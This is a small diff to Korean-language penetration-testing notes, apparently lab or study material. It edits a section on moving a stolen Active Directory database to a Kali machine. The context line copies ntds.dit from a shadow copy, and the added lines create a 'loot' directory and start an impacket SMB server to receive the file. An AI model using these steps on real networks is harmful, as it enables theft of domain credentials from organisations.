@@ -47,8 +47,10 @@ copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\ntds.dit C:\Te
 
 ## 칼리로 전송 후 파싱
 
+
 ```bash
-# SMB 공유로 전송
+# SMB 공유로 전송 받기(kali)
+mkdir -p /tmp/loot
 impacket-smbserver share /tmp/loot -smb2support
 ```
 
